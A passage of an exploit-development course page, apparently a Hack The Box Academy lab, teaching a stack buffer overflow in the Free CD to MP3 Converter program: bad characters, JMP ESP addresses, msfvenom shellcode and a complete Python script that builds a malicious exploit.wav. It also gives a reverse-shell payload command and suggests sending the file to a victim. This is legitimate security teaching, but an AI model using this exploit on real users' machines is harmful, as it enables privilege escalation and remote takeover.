+...<span class="hljs-property">SNIP</span>...
+</code></pre></div><div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0">Note: The <code>chars.wav</code> file may still be held by the debugger, and our python script may not be able to overwrite it. So, restart the program in <code>x32dbg</code> to release the file before running the exploit.</p>
+    </div>
+</div>
+<p>Once we have our new <code>chars.wav</code> file, we will once again load it in our program and use <code>--compare</code> with the new <code>ByteArray_2.bin</code> file to see whether both inputs match:
+<img class="md-image" src="../../assets/media/31/313056646bb5652b.webp" alt="Comparing memory region at 0x14F974 with file bytes, showing matches. Command: ERC --compare 0014F974 C:\Users\htb-student\Desktop\ByteArray_2.bin." width="1540" height="428" loading="lazy" decoding="async" data-full="../../assets/media/31/313056646bb5652b.webp" data-caption="Comparing memory region at 0x14F974 with file bytes, showing matches. Command: ERC --compare 0014F974 C:\Users\htb-student\Desktop\ByteArray_2.bin."></p>
+<p>As we can see, this time, both lines match perfectly until <code>0xFF</code>, meaning that there are no more bad characters in our input. If we had identified another bad character, we would repeat the same process as we just did for <code>Eliminating Bad Characters</code> until both lines match perfectly.</p>
+<p>So, now we know that we should avoid using <code>0x00</code> in the <code>EIP</code> address we want to execute or in our shellcode.</p>
+<div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0">Tip: We would find that the characters <code>0x00</code>, <code>0x0a</code>, <code>0x0d</code> are often found to be bad characters in many programs and many vulnerable functions (as discussed earlier). So, to save time, we can consider these to be bad characters from the beginning, and look for other bad characters.</p>
+    </div>
+</div>
+<div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0">Note: The found bad characters in this section may not reflect the real bad characters for our program, as this was just a demonstration of how to identify bad characters. Try to repeat the process to find the real bad characters, if any.</p>
+    </div>
+</div>
+</div></section>
+<section class="lesson" id="section-6" data-section="6"><div class="lesson-kicker">Bagian 06</div><h1>Finding a Return Instruction<a class="anchor" href="#section-6" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>As we have confirmed that we can control the address stored in <code>EIP</code> when the program executes the return instruction <code>ret</code>, we know that we can subvert the program execution and have it execute any instruction we want by writing the instruction's address to <code>EIP</code>, which would get executed after the return instruction <code>ret</code>.</p>
+<p>But what instructions are at our disposal? And how would a single assembly instruction help us in gaining code execution? This is what we will discuss in this section.</p>
+<hr>
+<h2 id="section-6-h2-1" class="anchored">Subverting Program Flow</h2>
+<p>To successfully subvert the program's execution flow, we must write a working address at <code>EIP</code> that leads to an instruction that will benefit us. Currently, we have only written 4 <code>B</code>'s to <code>EIP</code>, which (obviously) is not a working address, and when the program attempts to go to this address, it will fail, which will lead the entire program to crash.</p>
+<p>To find an address we can use, we must look at all of the instructions used or loaded by our program, pick one of them, and write its address at <code>EIP</code>. In modern systems with Address Space Layout Randomization (ASLR), if we choose an address, it will be useless, as it would change the next time our program runs since it gets randomized. In that case, we would have to follow a method of leaking the current set of addresses in real-time and use it in our exploit. However, we are not dealing with any of these types of protections in this module, so we can assume that the address we pick will not change, and we can safely use it in our program.</p>
+<p>To know what instruction to use, we must first know what we want this address to do. While more advanced binary exploitation methods like <code>ROP</code> rely on utilizing and mapping various local instructions to perform the attack (like sending a reverse shell), we do not have to get this advanced yet, since we are dealing with a program with most memory protections disabled.</p>
+<p>So, we will utilize a method known as <code>Jumping to Stack</code>.</p>
+<hr>
+<h2 id="section-6-h2-2" class="anchored">Jumping to Stack</h2>
+<p>As we already have input into the stack, which we are overflowing with data, we can potentially write instructions that will send us a reverse shell when executed (in the form of machine code/shellcode). Once we write our data to the stack, we can then direct the program execution flow to the stack, such that it starts executing our shellcode, at which point we would receive a reverse shell and gain control over the remote server.</p>
+<p>To direct the execution flow to the stack, we must write an address to <code>EIP</code> to do so. This can be done in two ways:</p>
+<ol>
+<li>Write the <code>ESP</code> address (top of the stack) to <code>EIP</code>, so it starts executing code found at the top stack</li>
+<li>Using a <code>JMP ESP</code> instruction, which directs the execution flow to the stack</li>
+</ol>
+<p>Before we continue, we must note that this method DOES NOT work with modern machines, as we have mentioned previously, and it is considered a legacy method of exploitation.<br>
+<img class="md-image" src="../../assets/media/de/de190705b852ba4f.webp" alt="Grandma with walker, text: 'Just overflow the shellcode on the stack and jump to it.' Young woman replies: 'Sure grandma, let's get you to bed.'" width="538" height="480" loading="lazy" decoding="async" data-full="../../assets/media/de/de190705b852ba4f.webp" data-caption="Grandma with walker, text: 'Just overflow the shellcode on the stack and jump to it.' Young woman replies: 'Sure grandma, let's get you to bed.'"></p>
+<p>Modern systems and programs are compiled with the <code>NX</code> bit on the stack or the <code>DEP</code> memory protection in Windows, which prevents executing any code written on the stack. So, even if we would write the shellcode on the stack, it would not be executable, nor would we find a <code>JMP ESP</code> instruction we can use within the program.</p>
+<p>However, as we mentioned at the beginning of the module, it is still very beneficial to start by learning such techniques, as they form more advanced techniques like <code>SEH</code> or <code>ROP</code>. Once we master this technique, our next step in binary exploitation would be to bypass protections and utilize more advanced methods to gain code execution without needing to write shellcode to the stack.</p>
+<hr>
+<h2 id="section-6-h2-3" class="anchored">Using ESP Address</h2>
+<p>Let's first try the most basic method of writing the address of the top of the stack <code>ESP</code>. Once we write an address to <code>EIP</code> and the program crashes on the return instruction <code>ret</code>, the debugger would stop at that point, and the <code>ESP</code> address at the point would match the beginning of our shellcode, similarly to how we saw our characters on the stack when looking for bad characters.  We can take note of the <code>ESP</code> address at this point, which in this case is <code>0014F974</code>:</p>
+<p><img class="md-image" src="../../assets/media/4e/4ecab561ee5aa89e.webp" alt="Registers EAX to EDI with values, ESP highlighted as 0014F974, EIP as 31684630." width="490" height="194" loading="lazy" decoding="async" data-full="../../assets/media/4e/4ecab561ee5aa89e.webp" data-caption="Registers EAX to EDI with values, ESP highlighted as 0014F974, EIP as 31684630."></p>
+<div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0">Tip: We can also look at the stack on the bottom right pane to find the same details.</p>
+    </div>
+</div>
+<p>This method may work for this particular program, but it is not a very reliable method on Windows machines. First, the input we are attacking here is an audio file, so we see that all characters are allowed without bad characters. However, in many cases, we may be attacking a string input or a program argument, in which case <code>0x00</code> would be a bad character, and we would not use the address of <code>ESP</code> since it begins with <code>00</code>.</p>
+<p>Another reason is that the address of <code>ESP</code> may not be the same on all machines. So, it may work throughout the debugging and exploit development process but may not be the same address when we fire the exploit at a real target, as it may have a different <code>ESP</code> address, at which point our exploit would fail.</p>
+<p>Nevertheless, let's note this address and continue, and we'll test both methods in the next section.</p>
+<hr>
+<h2 id="section-6-h2-4" class="anchored">Using JMP ESP</h2>
+<p>The more reliable way of executing shellcode loaded on the stack is to find an instruction used by the program that directs the program's execution flow to the stack. We can use several such instructions, but we will be using the most basic one, <code>JMP ESP</code>, that jumps to the top of the stack and continues the execution.</p>
+<h4>Locating Modules</h4>
+<p>To find this instruction, we must look through executables and libraries loaded by our program. This includes:</p>
+<ol>
+<li>The program's <code>.exe</code> file</li>
+<li>The program's own <code>.dll</code> libraries</li>
+<li>Any Windows <code>.dll</code> libraries used by the program</li>
+</ol>
+<p>To find a list of all loaded files by the program, we can use <code>ERC --ModuleInfo</code>, as follows:
+<img class="md-image" src="../../assets/media/9a/9a7ceee17980ffbc.webp" alt="Process 'cdextract' with 62 modules listed, showing base, entry point, size, and security features. Command: ERC --ModuleInfo --NXCompat." width="1600" height="392" loading="lazy" decoding="async" data-full="../../assets/media/9a/9a7ceee17980ffbc.webp" data-caption="Process 'cdextract' with 62 modules listed, showing base, entry point, size, and security features. Command: ERC --ModuleInfo --NXCompat."></p>
+<p>We find many modules loaded by the program. However, we can skip any files with:</p>
+<ul>
+<li><code>NXCompat</code>: As we are looking for a <code>JMP ESP</code> instruction, so the file should not have stack execution protection.</li>
+<li><code>Rebase</code> or <code>ASLR</code>: Since these protections would cause the addresses to change between runs</li>
+</ul>
+<p>As for <code>OS DLL</code>, if we are running on a newer Windows version like Windows 10, we can expect all OS DLL files to have all memory protections present, so we would not use any of them. If we were attacking an older Windows version like Windows XP, many of the loaded OS DLLs likely have no protections so that we can look for <code>JMP ESP</code> instructions in them as well.</p>
+<p>If we only consider files with <code>False</code> set to all protections, we would get the following list:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">------------------------------------------------------------------------------------------------------------------------ 
+ Base          | Entry point   | Size      | Rebase   | SafeSEH  | ASLR    | NXCompat | OS DLL  | Version, Name, and Path 
+------------------------------------------------------------------------------------------------------------------------ 
+0x400000        0xd88fc         0x11c000    False      False      False      False      False      C:\Program Files\CD to MP3 Freeware\cdextract.exe 
+0x672c0000      0x1000          0x13000     False      False      False      False      False      1.0rc1;AKRip32;C:\Program Files\CD to MP3 Freeware\akrip32.dll 
+0x10000000      0xa3e0          0xc000      False      False      False      False      False      C:\Program Files\CD to MP3 Freeware\ogg.dll
+</code></pre></div><p>As we can see, all of the files belong to the program itself, which indicates that the program and all of its files were compiled without any memory protection, which means we may find <code>JMP ESP</code> instructions in them. <code>The best option is to use an instruction from the program itself, as we'll be sure that this address will exist regardless of the version of Windows running the program</code>.</p>
+<h4>Searching for JMP ESP</h4>
+<p>Now that we have a list of loaded files that may include the instruction we are looking for, we can search them for usable instructions. To access any of these files, we can go to the <code>Symbols</code> tab by clicking on it or hitting <code>alt+e</code>:</p>
+<p><img class="md-image" src="../../assets/media/01/0115bf6394b8a2fb.webp" alt="List of modules with base addresses, including cdextract.exe, all unloaded." width="1093" height="152" loading="lazy" decoding="async" data-full="../../assets/media/01/0115bf6394b8a2fb.webp" data-caption="List of modules with base addresses, including cdextract.exe, all unloaded."></p>
+<p>We can start with <code>cdextract.exe</code> and double-click it to open view and search its instructions. To search for the <code>JMP ESP</code> instruction within the instructions of this file, we can click <code>ctrl+f</code>, which allows us to search for any instruction within the opened file <code>cdextract.exe</code>:
+<img class="md-image" src="../../assets/media/84/842eb4b5c209fe5c.webp" alt="Find Command dialog with 'jmp esp' entered." width="415" height="98" loading="lazy" decoding="async" data-full="../../assets/media/84/842eb4b5c209fe5c.webp" data-caption="Find Command dialog with 'jmp esp' entered."></p>
+<p>We can enter <code>jmp esp</code>, and it should show us if this file contains any of the instructions we searched for:
+<img class="md-image" src="../../assets/media/1e/1e893c224305166d.webp" alt="Disassembly view showing 'jmp esp' at multiple addresses." width="996" height="168" loading="lazy" decoding="async" data-full="../../assets/media/1e/1e893c224305166d.webp" data-caption="Disassembly view showing 'jmp esp' at multiple addresses."></p>
+<p>As we can see, we found the following matches:</p>
+<div class="code-block"><div class="code-head"><span>text</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-text">Address  Disassembly
+<span class="hljs-number">00419D0B</span> jmp esp
+<span class="hljs-number">00463B91</span> jmp esp
+<span class="hljs-number">00477A8B</span> jmp esp
+<span class="hljs-number">0047E58B</span> jmp esp
+<span class="hljs-number">004979F4</span> jmp esp
+</code></pre></div><div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0">Note: We can also search for <code>CALL ESP</code>, which will also jump to the stack.</p>
+    </div>
+</div>
+<p>As is the case with the address when using the <code>ESP</code> address, <code>we must ensure that the instruction address does not contain any bad characters</code>. Otherwise, our payload would get truncated, and the attack would fail. However, in our case, we do not have any bad characters, so we can choose any of the above addresses.</p>
+<p>We can double-click on any of the results to see the instruction in the main file disassembly and double-check that it is indeed a <code>JMP ESP</code> instruction.</p>
+<p>We can also check the other loaded <code>.dll</code> files to see whether they contain any useful instructions, just in case any of the above did not work correctly. To do so, we can go back to the <code>Symbols</code> tab, double-clicking on the file we want to search, and then do the same process to search for the <code>JMP ESP</code> instruction.</p>
+<p>If we had a large list of loaded modules, we could search through all of them by right-clicking on the main top right <code>CPU</code> pane and selecting <code>Search For&gt; All Modules&gt; Command</code>, then entering <code>jmp esp</code>. However, this may return a large list of results, some of which may not be usable. This is dependent on the protections present for its binary and if it is directly accessible by our program. Because of this, it's best to try to search within individual files first.</p>
+<h4>Searching for Patterns</h4>
+<p>Another example of a basic command to jump to the stack is <code>PUSH ESP</code> followed by <code>RET</code>. Since we are searching for two instructions, in this case, we should search using the machine code rather than the assembly instructions. We can use <a href="https://defuse.ca/online-x86-assembler.htm" target="_blank" rel="noopener noreferrer">Online Assemblers</a>, or the <code>msf-nasm_shell</code> tool found in <code>PwnBox</code> to convert any assembly instructions to machine code. Both of these take an assembly instruction and give us the corresponding machine code.</p>
+<p>After using one of these, we would find that the machine code for <code>JMP ESP</code> is <code>FFE4</code>, and for <code>PUSH ESP; RET</code> is <code>54C3</code>. Now we can search using this pattern by clicking <code>ctrl+b</code> in the <code>CPU</code> pane and entering the pattern <code>54C3</code>:</p>
+<p><img class="md-image" src="../../assets/media/d4/d4a7e766baeda646.webp" alt="Find Pattern dialog with fields for ASCII, UNICODE, UTF-8, and Hex showing '54 C3'." width="771" height="298" loading="lazy" decoding="async" data-full="../../assets/media/d4/d4a7e766baeda646.webp" data-caption="Find Pattern dialog with fields for ASCII, UNICODE, UTF-8, and Hex showing '54 C3'."></p>
+<p>Once we do, we would find a few other addresses we can use as well:
+<img class="md-image" src="../../assets/media/e7/e72d3c423aa981a5.webp" alt="Pattern 54C3 found at addresses 0047D4F5, 0047D4FD, 00483D0E." width="998" height="140" loading="lazy" decoding="async" data-full="../../assets/media/e7/e72d3c423aa981a5.webp" data-caption="Pattern 54C3 found at addresses 0047D4F5, 0047D4FD, 00483D0E."></p>
+<p>We can double-click any of them and confirm that it is indeed a <code>PUSH ESP</code> instruction followed by a <code>RET</code> instruction:</p>
+<p><img class="md-image" src="../../assets/media/9e/9ed315be1fc8bf38.webp" alt="Disassembly showing 'push esp' at 0047D4F5 and 'ret' at 0047D4F6." width="890" height="39" loading="lazy" decoding="async" data-full="../../assets/media/9e/9ed315be1fc8bf38.webp" data-caption="Disassembly showing 'push esp' at 0047D4F5 and 'ret' at 0047D4F6."></p>
+<hr>
+<h2 id="section-6-h2-5" class="anchored">Summary</h2>
+<p>We have discussed many methods to find an instruction that would execute the shellcode we load on the stack:</p>
+<ol>
+<li>We can use the <code>ESP</code> address</li>
+<li>We can search loaded modules with disabled security for <code>JMP ESP</code> instructions</li>
+<li>We can search for Assembly Instructions or search for machine code patterns</li>
+<li>Any address we pick must not contain any bad characters</li>
+</ol>
+</div></section>
+<section class="lesson" id="section-7" data-section="7"><div class="lesson-kicker">Bagian 07</div><h1>Jumping to Shellcode<a class="anchor" href="#section-7" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>So far in our exercise to identify and exploit a stack-based buffer overflow vulnerability, we have done the following:</p>
+<ol>
+<li>Fuzzed Parameters</li>
+<li>Controlled EIP</li>
+<li>Identified Bad Characters</li>
+<li>Found a Return Instruction</li>
+</ol>
+<p>The final step is to write some shellcode on the stack that gets executed when the Return Addresses we found earlier are executed since we look for addresses of instructions that execute the code written on the top of the stack.</p>
+<hr>
+<h2 id="section-7-h2-1" class="anchored">Shellcode Generation</h2>
+<p>We've thoroughly discussed shellcode generation in the <a href="https://academy.hackthebox.com/course/preview/intro-to-assembly-language" target="_blank" rel="noopener noreferrer">Intro to Assembly Language</a> module and the various methods to do so. In some instances, we may find ourselves limited to a very short buffer space, where we would not have many bytes to write to and may have to use one of the methods discussed to generate a short shellcode. However, we are dealing with thousands of bytes of buffer in our case, so we would not have to worry about such limitations.</p>
+<p>So, to generate our shellcode, we will use <code>msfvenom</code>, which can generate shellcodes for Windows systems, while tools like <code>pwntools</code> currently only support Linux shellcodes.</p>
+<p>First, we can list all available payloads for <code>Windows 32-bit</code>, as follows:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">msfvenom -l payloads | grep windows
+
+...SNIP...
+    windows/exec                                        Execute an arbitrary command
+    windows/format_all_drives                           This payload formats all mounted disks in Windows (aka ShellcodeOfDeath). After formatting, this payload sets the volume label to the string specified in the VOLUMELABEL option. If the code is unable to access a drive for
+    windows/loadlibrary                                 Load an arbitrary library path
+    windows/messagebox                                  Spawns a dialog via MessageBox using a customizable title, text &amp; icon
+...SNIP...
+</code></pre></div><p>For initial testing, let's try <code>windows/exec</code> and execute <code>calc.exe</code> to open the Windows calculator if our exploit is successful. To do this, we'll use <code>CMD=calc.exe</code>, <code>-f 'python'</code> since we are using a python exploit, and <code>-b</code> to specify any bad characters:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">msfvenom -p 'windows/exec' CMD='calc.exe' -f 'python' -b '\x00'
+
+...SNIP...
+buf =  b""
+buf += b"\xd9\xec\xba\x3d\xcb\x9e\x28\xd9\x74\x24\xf4\x58\x29"
+buf += b"\xc9\xb1\x31\x31\x50\x18\x03\x50\x18\x83\xc0\x39\x29"
+buf += b"\x6b\xd4\xa9\x2f\x94\x25\x29\x50\x1c\xc0\x18\x50\x7a"
+...SNIP...
+</code></pre></div><div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0">Note: We used the <code>-b</code> to showcase how to eliminate any bad characters from our shellcode, where we can add all bad characters we need to eliminate (e.g. <code>'\x00\x0a\x0d'</code>). Even if our shellcode did not have any bad characters, this shellcode should still run, though the final shellcode is usually longer if we specify bad characters</p>
+    </div>
+</div>
+<p>Next, we can copy the <code>buf</code> variable into our exploit, where we will now define the final function <code>def exploit()</code>, which will be our main exploit code:</p>
+<div class="code-block"><div class="code-head"><span>python</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-python"><span class="hljs-keyword">def</span> <span class="hljs-title function_">exploit</span>():
+    <span class="hljs-comment"># msfvenom -p 'windows/exec' CMD='calc.exe' -f 'python' -b '\x00'</span>
+    buf =  <span class="hljs-string">b""</span>
+    buf += <span class="hljs-string">b"\xd9\xec\xba\x3d\xcb\x9e\x28\xd9\x74\x24\xf4\x58\x29"</span>
+    ...<span class="hljs-property">SNIP</span>...
+    buf += <span class="hljs-string">b"\xfd\x2c\x39\x51\x60\xbf\xa1\xb8\x07\x47\x43\xc5"</span>
+</code></pre></div><div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0">Tip: It is advised as a best practice to add a comment above any shellcode with the command used to generate it, in case we want to modify it or regenerate it in the future, or if we just wanted to know what it will execute.</p>
+    </div>
+</div>
+<hr>
+<h2 id="section-7-h2-2" class="anchored">The Final Payload</h2>
+<p>Now that we have our shellcode, we can write the final payload that we'll write to the <code>.wav</code> file to be opened in our program. So far, we know the following:</p>
+<ol>
+<li><code>buffer</code>: We can fill the buffer by writing <code>b"A"*offset</code></li>
+<li><code>EIP</code>: The following 4 bytes should be our return address</li>
+<li><code>buf</code>: After that, we can add our shellcode</li>
+</ol>
+<p>In the previous section, we've found multiple return addresses that can work in executing any shellcode we write on the stack:</p>
+<div class="table-wrap"><table><thead>
+<tr>
+<th><code>ESP</code></th>
+<th><code>JMP ESP</code></th>
+<th><code>PUSH ESP; RET</code></th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>0014F974</code></td>
+<td><code>00419D0B</code></td>
+<td><code>0047D4F5</code></td>
+</tr>
+<tr>
+<td>-</td>
+<td><code>00463B91</code></td>
+<td><code>00483D0E</code></td>
+</tr>
+<tr>
+<td>-</td>
+<td><code>00477A8B</code></td>
+<td>-</td>
+</tr>
+<tr>
+<td>-</td>
+<td><code>0047E58B</code></td>
+<td>-</td>
+</tr>
+<tr>
+<td>-</td>
+<td><code>004979F4</code></td>
+<td>-</td>
+</tr>
+</tbody>
+</table></div><p>Any of these should work in executing the shellcode we write on the stack (feel free to test some of them). We will start with the most reliable one, <code>JMP ESP</code>, and we'll pick the first address <code>00419D0B</code> and write it as our return address.</p>
+<p>To convert it from <code>hex</code> to an address in Little Endian, we'll use a python function called <code>pack</code> found in the <code>struct</code> library. We can import this function by adding the following line at the beginning of our code:</p>
+<div class="code-block"><div class="code-head"><span>python</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-python"><span class="hljs-keyword">from</span> struct <span class="hljs-keyword">import</span> pack
+</code></pre></div><p>Now we can use <code>pack</code> to turn our address into its proper format, and use '<code>&lt;L</code>' to specify that we want it in Little Endian formatting:</p>
+<div class="code-block"><div class="code-head"><span>python</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-python">    offset = <span class="hljs-number">4112</span>
+    buffer = <span class="hljs-string">b"A"</span>*offset
+    eip = pack(<span class="hljs-string">'&lt;L'</span>, <span class="hljs-number">0x00419D0B</span>)
+</code></pre></div><hr>
+<h2 id="section-7-h2-3" class="anchored">Shellcode Padding</h2>
+<p>Now that we have <code>buffer</code> and <code>eip</code>, we can add our shellcode <code>buf</code> after them and generate our <code>.wav</code> file. However, depending on the program's current Stack Frame and Stack Alignment, by the time our <code>JMP ESP</code> instruction is executed, the top of the stack address <code>ESP</code> may have moved slightly. The first few bytes of our shellcode may get skipped, which will lead the shellcode to fail. (You can check the <a href="https://academy.hackthebox.com/module/details/85" target="_blank" rel="noopener noreferrer">Intro to Assembly Language</a> module to get a better understanding of Stack Alignment).</p>
+<p>One way to solve this is to add a few junk bytes before our shellcode and keep testing the code until we find out exactly how many bytes get skipped before our shellcode. This is so we can precisely land at the beginning of our shellcode when our <code>JMP ESP</code> instruction is executed. However, we only need to resort to this method if we had a limited buffer space since it takes several attempts to precisely find which byte position of our shellcode the execution starts.</p>
+<p>To avoid having to do this, we can add a few <code>NOP</code> bytes before our shellcode, which has the machine code <code>0x90</code>. The assembly instruction <code>NOP</code> is short for <code>No Operation</code>, and it is used in assembly for things like waiting for other operations to finish. So, if the <code>JMP ESP</code> execution starts at one of these bytes, the program will not crash and will execute these bytes by doing nothing until it reaches the beginning of our shellcode. At which point, our entire shellcode should get executed and should run successfully.</p>
+<p>The stack alignment needed is usually not more than <code>16</code> bytes in most cases, and it may rarely reach <code>32</code> bytes. Since we have a lot of buffer space, we'll just add <code>32</code> bytes of <code>NOP</code> before our shellcode, which should guarantee that the execution starts somewhere within these bytes, and continue to execute our main shellcode:</p>
+<div class="code-block"><div class="code-head"><span>python</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-python">    nop = <span class="hljs-string">b"\x90"</span>*<span class="hljs-number">32</span>
+</code></pre></div><hr>
+<h2 id="section-7-h2-4" class="anchored">Writing Payload to File</h2>
+<p>With that, our final payload should look as follows:</p>
+<div class="code-block"><div class="code-head"><span>python</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-python">    offset = <span class="hljs-number">4112</span>
+    buffer = <span class="hljs-string">b"A"</span>*offset
+    eip = pack(<span class="hljs-string">'&lt;L'</span>, <span class="hljs-number">0x00419D0B</span>)
+    nop = <span class="hljs-string">b"\x90"</span>*<span class="hljs-number">32</span>
+    payload = buffer + eip + nop + buf
+</code></pre></div><p>We can then write <code>payload</code> to a <code>exploit.wav</code> file, like we did in previous functions:</p>
+<div class="code-block"><div class="code-head"><span>python</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-python">    <span class="hljs-keyword">with</span> <span class="hljs-built_in">open</span>(<span class="hljs-string">'exploit.wav'</span>, <span class="hljs-string">'wb'</span>) <span class="hljs-keyword">as</span> f:
+        f.<span class="hljs-title function_ invoke__">write</span>(payload)
+</code></pre></div><p>Once we assemble all of these parts, our final <code>exploit()</code> function should look as follows:</p>
+<div class="code-block"><div class="code-head"><span>python</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-python"><span class="hljs-keyword">def</span> <span class="hljs-title function_">exploit</span>():
+    <span class="hljs-comment"># msfvenom -p 'windows/exec' CMD='calc.exe' -f 'python' -b '\x00'</span>
+    buf = <span class="hljs-string">b""</span>
+    ...<span class="hljs-property">SNIP</span>...
+    buf += <span class="hljs-string">b"\xfd\x2c\x39\x51\x60\xbf\xa1\xb8\x07\x47\x43\xc5"</span>
+
+    offset = <span class="hljs-number">4112</span>
+    buffer = <span class="hljs-string">b"A"</span>*offset
+    eip = pack(<span class="hljs-string">'&lt;L'</span>, <span class="hljs-number">0x00419D0B</span>)
+    nop = <span class="hljs-string">b"\x90"</span>*<span class="hljs-number">32</span>
+    payload = buffer + eip + nop + buf
+
+    <span class="hljs-keyword">with</span> <span class="hljs-built_in">open</span>(<span class="hljs-string">'exploit.wav'</span>, <span class="hljs-string">'wb'</span>) <span class="hljs-keyword">as</span> f:
+        f.<span class="hljs-title function_ invoke__">write</span>(payload)
+
+exploit()
+</code></pre></div><p>We can now run our code with <code>F5</code> in <code>IDLE</code> to generate the <code>exploit.wav</code> file. Once we do, we can run the <code>Free CD to MP3 Converter</code> program (we don't need to run it in <code>x32dbg</code>) and load our file to it:</p>
+<p><img class="md-image" src="../../assets/media/b7/b77b3ef834f15d98.webp" alt="Calculator app open in Standard mode, displaying zero." width="1132" height="553" loading="lazy" decoding="async" data-full="../../assets/media/b7/b77b3ef834f15d98.webp" data-caption="Calculator app open in Standard mode, displaying zero."></p>
+<p>As we can see, our program did crash, but we successfully exploited it and ran our shellcode, which opened <code>calc.exe</code>.</p>
+<hr>
+<h2 id="section-7-h2-5" class="anchored">Gaining Code Execution</h2>
+<p>The final step would be to utilize this exploit to gain code execution. Since we are dealing with a local buffer overflow running in a machine we have user-level access to, we will usually use this exploit to escalate our privileges to the admin user if a local admin executed this program. Another way to utilize this is by writing a malicious <code>.wav</code> file that sends back a reverse shell. We would then share this malicious file with a user that uses this vulnerable application and ask them to encode our malicious <code>.wav</code> file. When they do, we would receive a reverse shell and gain control over their PC.</p>
+<p>To do either of these options, all we have to do is change our shellcode to do something else. For local privilege escalation, we can use the same command we used for <code>calc.exe</code>, but use <code>CMD=cmd.exe</code> instead, as follows:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">msfvenom -p 'windows/exec' CMD='cmd.exe' -f 'python' -b '\x00'
+
+...SNIP...
+buf =  b""
+buf += b"\xd9\xc8\xb8\x7c\x9f\x8c\x72\xd9\x74\x24\xf4\x5d\x33"
+buf += b"\xc9\xb1\x31\x83\xed\xfc\x31\x45\x13\x03\x39\x8c\x6e"
+...SNIP...
+</code></pre></div><p>If we wanted to get a reverse shell, there are many <code>msfvenom</code> payloads we can use, which we can get a list of as follows:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">msfvenom -l payloads | grep windows | grep reverse
+
+...SNIP...
+    windows/shell/reverse_tcp                           Spawn a piped command shell (staged). Connect back to the attacker
+    windows/shell/reverse_tcp_allports                  Spawn a piped command shell (staged). Try to connect back to the attacker, on all possible ports (1-65535, slowly)
+    windows/shell/reverse_tcp_dns                       Spawn a piped command shell (staged). Connect back to the attacker
+    windows/shell/reverse_tcp_rc4                       Spawn a piped command shell (staged). Connect back to the attacker
+    windows/shell/reverse_tcp_rc4_dns                   Spawn a piped command shell (staged). Connect back to the attacker
+    windows/shell/reverse_tcp_uuid                      Spawn a piped command shell (staged). Connect back to the attacker with UUID Support
+    windows/shell/reverse_udp                           Spawn a piped command shell (staged). Connect back to the attacker with UUID Support
+    windows/shell_reverse_tcp                           Connect back to attacker and spawn a command shell
+...SNIP...
+</code></pre></div><p>We can use the <code>windows/shell_reverse_tcp</code> payload as follows:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">msfvenom -p 'windows/shell_reverse_tcp' LHOST=OUR_IP LPORT=OUR_LISTENING_PORT -f 'python'
+
+...SNIP...
+buf =  b""
+buf += b"\xd9\xc8\xb8\x7c\x9f\x8c\x72\xd9\x74\x24\xf4\x5d\x33"
+...SNIP...
+</code></pre></div><p>We can replace the <code>buf</code> shellcode in our exploit with either of these and test it. Let's assume we have access to a machine where we have the privilege to run this program as an administrator. We will write the shellcode for local privilege escalation in our exploit, generate our <code>exploit.wav</code> file, and load it into the program:</p>
+<p><img class="md-image" src="../../assets/media/c2/c29c95199898537a.webp" alt="Command prompt open at C:\Users\htb-student\Desktop>." width="978" height="510" loading="lazy" decoding="async" data-full="../../assets/media/c2/c29c95199898537a.webp" data-caption="Command prompt open at C:\Users\htb-student\Desktop>."></p>
+<p>As we can see, this time, a <code>cmd.exe</code> window popped up, and we see in its title <code>Administrator</code>, which means that it is indeed running with escalated privileges, matching the user who was running <code>Free CD to MP3 Converter</code>.</p>
+<p>Try to use the second shellcode to get a reverse shell on your Linux VM/<code>PwnBox</code>.</p>
+<div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0">You can download the final exploit code from the following link. Don't forget to rename it from <code>.txt</code> to <code>.py</code>.</p>
+    </div>
+</div>
+<p><a href="https://cdn.services-k8s.prod.aws.htb.systems/content/modules/89/scripts/win32bof_exploit_py.txt" target="_blank" rel="noopener noreferrer">Download win32bof_exploit_py.txt here</a></p>
+</div></section>
+<section class="lesson" id="section-8" data-section="8"><div class="lesson-kicker">Bagian 08</div><h1>Remote Fuzzing<a class="anchor" href="#section-8" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>We have so far completed a local buffer overflow exercise, which covered all essential parts of a stack-based buffer overflow exercise. When it comes to remote exploitation, the main difference would be in exploit scripting, while the core parts of buffer overflow exploitation are the same.</p>
+<hr>
